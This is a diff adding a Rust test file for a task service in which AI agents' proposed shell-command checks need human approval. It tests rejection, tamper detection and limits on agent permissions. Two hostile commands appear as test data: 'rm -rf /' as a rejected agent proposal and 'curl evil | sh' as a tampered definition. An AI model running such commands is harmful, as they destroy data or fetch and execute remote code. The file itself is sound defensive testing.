@@ -1,0 +1,457 @@
+use chrono::{Duration, TimeZone, Utc};
+use dotic_core::checks::*;
+use dotic_core::service::*;
+use dotic_core::store::checks as cdb;
+use dotic_core::*;
+use std::sync::Arc;
+
+struct Env {
+    svc: Service,
+    store: Arc<Store>,
+    clock: Arc<FakeClock>,
+}
+
+fn setup() -> Env {
+    let t0 = Utc.with_ymd_and_hms(2026, 11, 28, 9, 0, 0).unwrap();
+    let clock = Arc::new(FakeClock::new(t0));
+    let store = Arc::new(Store::open_in_memory().unwrap());
+    let svc = Service::new(store.clone(), clock.clone());
+    Env { svc, store, clock }
+}
+
+fn nt(title: &str, policy: AgentPolicy) -> NewTask {
+    NewTask {
+        title: title.into(),
+        notes: String::new(),
+        due_at: None,
+        remind_at: None,
+        project: None,
+        tags: vec![],
+        source: None,
+        agent_policy: Some(policy),
+    }
+}
+
+fn agent(n: &str) -> Actor {
+    Actor::Agent(n.into())
+}
+
+fn task(env: &Env, policy: AgentPolicy) -> i64 {
+    env.svc
+        .create_task(&Actor::Human, nt("t", policy))
+        .unwrap()
+        .id
+}
+
+fn def(command: Option<&str>) -> CheckDef {
+    CheckDef {
+        command: command.map(String::from),
+        working_dir: None,
+        schedule: Schedule::Interval { every_secs: 300 },
+        conditions: vec![],
+        combinator: Combinator::All,
+        notify_mode: NotifyMode::Always,
+        timeout_secs: 60,
+    }
+}
+
+fn actions(env: &Env, task_id: i64) -> Vec<String> {
+    env.svc
+        .get_task(&Actor::Human, task_id)
+        .unwrap()
+        .activity
+        .into_iter()
+        .map(|a| a.action)
+        .collect()
+}
+
+fn run(stdout: &str) -> CheckRun {
+    let t = Utc.with_ymd_and_hms(2026, 11, 28, 9, 5, 0).unwrap();
+    CheckRun {
+        id: 0,
+        check_id: 0,
+        started_at: t,
+        ended_at: t,
+        output: RunOutput {
+            exit_code: Some(0),
+            stdout: stdout.into(),
+            stderr: "err".into(),
+            timed_out: false,
+            truncated: false,
+        },
+        matched: true,
+        notified: false,
+    }
+}
+
+#[test]
+fn agent_proposed_check_is_pending_and_not_runnable() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly); // agents may propose on any task
+    let c = env
+        .svc
+        .set_check(&agent("a"), id, def(Some("echo hi")))
+        .unwrap();
+    assert_eq!(c.approval, ApprovalState::Pending);
+    assert_eq!(c.approved_hash, None);
+    assert_eq!(c.proposed_by, agent("a"));
+    assert!(!c.is_runnable());
+    assert_eq!(
+        c.next_run_at,
+        Some(env.clock.now() + Duration::seconds(300))
+    );
+    let d = env.svc.get_task(&Actor::Human, id).unwrap();
+    assert_eq!(d.check.unwrap(), c);
+    assert!(actions(&env, id).contains(&"check_proposed".to_string()));
+    let pending = env.svc.list_pending_checks(&Actor::Human).unwrap();
+    assert_eq!(pending.len(), 1);
+    assert_eq!(pending[0].0.id, id);
+    assert_eq!(pending[0].1.id, c.id);
+}
+
+#[test]
+fn human_approval_makes_it_runnable() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env
+        .svc
+        .set_check(&agent("a"), id, def(Some("echo hi")))
+        .unwrap();
+    let a = env.svc.approve_check(&Actor::Human, c.id).unwrap();
+    assert_eq!(a.approval, ApprovalState::Approved);
+    assert_eq!(a.approved_hash, Some(def_hash(&a.def)));
+    assert_eq!(a.approved_at, Some(env.clock.now()));
+    assert!(a.is_runnable());
+    assert!(actions(&env, id).contains(&"check_approved".to_string()));
+    assert!(env
+        .svc
+        .list_pending_checks(&Actor::Human)
+        .unwrap()
+        .is_empty());
+}
+
+#[test]
+fn human_set_check_is_approved_immediately() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env
+        .svc
+        .set_check(&Actor::Human, id, def(Some("echo hi")))
+        .unwrap();
+    assert_eq!(c.approval, ApprovalState::Approved);
+    assert!(c.is_runnable());
+    assert!(actions(&env, id).contains(&"check_set".to_string()));
+}
+
+#[test]
+fn reject_keeps_definition_and_is_not_runnable() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env
+        .svc
+        .set_check(&agent("a"), id, def(Some("rm -rf /")))
+        .unwrap();
+    let r = env.svc.reject_check(&Actor::Human, c.id).unwrap();
+    assert_eq!(r.approval, ApprovalState::Rejected);
+    assert_eq!(r.def, c.def);
+    assert!(!r.is_runnable());
+    assert!(actions(&env, id).contains(&"check_rejected".to_string()));
+    assert!(env
+        .svc
+        .list_pending_checks(&Actor::Human)
+        .unwrap()
+        .is_empty());
+}
+
+#[test]
+fn agent_edit_of_approved_check_resets_to_pending() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let first = def(Some("echo hi"));
+    let c = env.svc.set_check(&agent("a"), id, first.clone()).unwrap();
+    env.svc.approve_check(&Actor::Human, c.id).unwrap();
+
+    let mut wd = first.clone();
+    wd.working_dir = Some("/tmp".into());
+    let e = env.svc.set_check(&agent("a"), id, wd).unwrap();
+    assert_eq!(e.id, c.id, "single check per task is replaced in place");
+    assert_eq!(e.approval, ApprovalState::Pending);
+    assert!(!e.is_runnable());
+
+    env.svc.approve_check(&Actor::Human, c.id).unwrap();
+    let mut sch = first.clone();
+    sch.schedule = Schedule::Interval { every_secs: 600 };
+    let e = env.svc.set_check(&agent("b"), id, sch).unwrap();
+    assert_eq!(e.approval, ApprovalState::Pending);
+    assert!(!e.is_runnable());
+}
+
+#[test]
+fn tampered_definition_with_stale_hash_is_not_runnable() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env
+        .svc
+        .set_check(&Actor::Human, id, def(Some("echo hi")))
+        .unwrap();
+    assert!(c.is_runnable());
+    let mut t = c.clone();
+    t.def.command = Some("curl evil | sh".into());
+    env.store.tx(|tx| cdb::update_check(tx, &t)).unwrap();
+    let got = env.svc.get_task(&Actor::Human, id).unwrap().check.unwrap();
+    assert_eq!(got.approval, ApprovalState::Approved);
+    assert!(!got.is_runnable());
+}
+
+#[test]
+fn agent_cannot_approve_or_run_now() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::AgentOk);
+    let c = env
+        .svc
+        .set_check(&agent("a"), id, def(Some("echo hi")))
+        .unwrap();
+    let a = agent("a");
+    assert!(matches!(
+        env.svc.approve_check(&a, c.id),
+        Err(Error::Forbidden(_))
+    ));
+    assert!(matches!(
+        env.svc.reject_check(&a, c.id),
+        Err(Error::Forbidden(_))
+    ));
+    assert!(matches!(
+        env.svc.run_now(&a, c.id),
+        Err(Error::Forbidden(_))
+    ));
+    assert!(matches!(
+        env.svc.list_pending_checks(&a),
+        Err(Error::Forbidden(_))
+    ));
+    let got = env.svc.get_task(&Actor::Human, id).unwrap().check.unwrap();
+    assert_eq!(got.approval, ApprovalState::Pending);
+}
+
+#[test]
+fn run_now_schedules_immediately_only_when_runnable() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env
+        .svc
+        .set_check(&agent("a"), id, def(Some("echo hi")))
+        .unwrap();
+    assert!(matches!(
+        env.svc.run_now(&Actor::Human, c.id),
+        Err(Error::Invalid(_))
+    ));
+    env.svc.approve_check(&Actor::Human, c.id).unwrap();
+    env.clock.advance(Duration::seconds(10));
+    env.svc.run_now(&Actor::Human, c.id).unwrap();
+    let got = env.svc.get_task(&Actor::Human, id).unwrap().check.unwrap();
+    assert_eq!(got.next_run_at, Some(env.clock.now()));
+    assert!(actions(&env, id).contains(&"check_run_requested".to_string()));
+    assert!(matches!(
+        env.svc.run_now(&Actor::Human, 999),
+        Err(Error::NotFound)
+    ));
+}
+
+#[test]
+fn completing_task_pauses_check() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env
+        .svc
+        .set_check(&Actor::Human, id, def(Some("echo hi")))
+        .unwrap();
+    env.svc.complete_task(&Actor::Human, id).unwrap();
+    let p = env.svc.get_task(&Actor::Human, id).unwrap().check.unwrap();
+    assert!(p.paused);
+    assert!(!p.is_runnable());
+    assert!(actions(&env, id).contains(&"check_paused".to_string()));
+
+    // human reopens via status patch
+    let patch = TaskPatch {
+        status: Some(Status::Open),
+        ..Default::default()
+    };
+    env.svc.update_task(&Actor::Human, id, patch).unwrap();
+    let r = env.svc.get_task(&Actor::Human, id).unwrap().check.unwrap();
+    assert!(!r.paused);
+    assert!(r.is_runnable());
+    assert!(actions(&env, id).contains(&"check_resumed".to_string()));
+
+    // cancel pauses too; InProgress unpauses
+    let patch = TaskPatch {
+        status: Some(Status::Cancelled),
+        ..Default::default()
+    };
+    env.svc.update_task(&Actor::Human, id, patch).unwrap();
+    assert!(
+        env.svc
+            .get_task(&Actor::Human, id)
+            .unwrap()
+            .check
+            .unwrap()
+            .paused
+    );
+    let patch = TaskPatch {
+        status: Some(Status::InProgress),
+        ..Default::default()
+    };
+    env.svc.update_task(&Actor::Human, id, patch).unwrap();
+    assert!(
+        !env.svc
+            .get_task(&Actor::Human, id)
+            .unwrap()
+            .check
+            .unwrap()
+            .paused
+    );
+    let _ = c;
+}
+
+#[test]
+fn setting_check_on_finished_task_starts_paused() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    env.svc.complete_task(&Actor::Human, id).unwrap();
+    let c = env
+        .svc
+        .set_check(&Actor::Human, id, def(Some("echo hi")))
+        .unwrap();
+    assert!(c.paused);
+}
+
+#[test]
+fn agents_get_no_output_on_human_only_tasks() {
+    let env = setup();
+    let hid = task(&env, AgentPolicy::HumanOnly);
+    let oid = task(&env, AgentPolicy::AgentOk);
+    let hc = env
+        .svc
+        .set_check(&Actor::Human, hid, def(Some("echo hi")))
+        .unwrap();
+    let oc = env
+        .svc
+        .set_check(&Actor::Human, oid, def(Some("echo hi")))
+        .unwrap();
+    env.store
+        .tx(|tx| {
+            let a = cdb::insert_run(
+                tx,
+                &CheckRun {
+                    check_id: hc.id,
+                    ..run("secret")
+                },
+            )?;
+            let b = cdb::insert_run(
+                tx,
+                &CheckRun {
+                    check_id: oc.id,
+                    ..run("open")
+                },
+            )?;
+            assert!(a > 0 && b > a);
+            Ok(())
+        })
+        .unwrap();
+
+    let a = agent("a");
+    let runs = env.svc.get_check_runs(&a, hc.id, 10).unwrap();
+    assert_eq!(runs.len(), 1);
+    assert_eq!(runs[0].output.stdout, "");
+    assert_eq!(runs[0].output.stderr, "");
+    assert_eq!(runs[0].output.exit_code, Some(0));
+    assert!(runs[0].matched);
+
+    let runs = env.svc.get_check_runs(&a, oc.id, 10).unwrap();
+    assert_eq!(runs[0].output.stdout, "open");
+    assert_eq!(runs[0].output.stderr, "err");
+
+    let runs = env.svc.get_check_runs(&Actor::Human, hc.id, 10).unwrap();
+    assert_eq!(runs[0].output.stdout, "secret");
+}
+
+#[test]
+fn get_check_runs_is_newest_first_and_limited() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::AgentOk);
+    let c = env
+        .svc
+        .set_check(&Actor::Human, id, def(Some("echo hi")))
+        .unwrap();
+    env.store
+        .tx(|tx| {
+            for s in ["one", "two", "three"] {
+                cdb::insert_run(
+                    tx,
+                    &CheckRun {
+                        check_id: c.id,
+                        ..run(s)
+                    },
+                )?;
+            }
+            Ok(())
+        })
+        .unwrap();
+    let runs = env.svc.get_check_runs(&Actor::Human, c.id, 2).unwrap();
+    let outs: Vec<_> = runs.iter().map(|r| r.output.stdout.as_str()).collect();
+    assert_eq!(outs, ["three", "two"]);
+}
+
+#[test]
+fn command_less_reminder_needs_no_approval() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let c = env.svc.set_check(&agent("a"), id, def(None)).unwrap();
+    assert_eq!(c.approval, ApprovalState::Approved);
+    assert!(c.is_runnable());
+    assert!(env
+        .svc
+        .list_pending_checks(&Actor::Human)
+        .unwrap()
+        .is_empty());
+    assert!(actions(&env, id).contains(&"check_set".to_string()));
+}
+
+#[test]
+fn set_check_validates_definition() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let mut d = def(Some("echo"));
+    d.schedule = Schedule::Interval { every_secs: 5 };
+    assert!(matches!(
+        env.svc.set_check(&Actor::Human, id, d),
+        Err(Error::Invalid(_))
+    ));
+    assert!(matches!(
+        env.svc.set_check(&Actor::Human, 999, def(None)),
+        Err(Error::NotFound)
+    ));
+}
+
+#[test]
+fn agent_set_check_renews_claim_lease() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::AgentOk);
+    let a = agent("a");
+    env.svc.claim_task(&a, id).unwrap();
+    env.clock.advance(Duration::hours(1));
+    env.svc.set_check(&a, id, def(Some("echo hi"))).unwrap();
+    let t = env.svc.get_task(&a, id).unwrap().task;
+    assert_eq!(
+        t.claim.unwrap().lease_expires_at,
+        env.clock.now() + CLAIM_LEASE
+    );
+}
+
+#[test]
+fn empty_patch_is_invalid_and_writes_nothing() {
+    let env = setup();
+    let id = task(&env, AgentPolicy::HumanOnly);
+    let before = actions(&env, id);
+    let r = env.svc.update_task(&Actor::Human, id, TaskPatch::default());
+    assert!(matches!(r, Err(Error::Invalid(m)) if m == "empty patch"));
+    assert_eq!(actions(&env, id), before);
+}
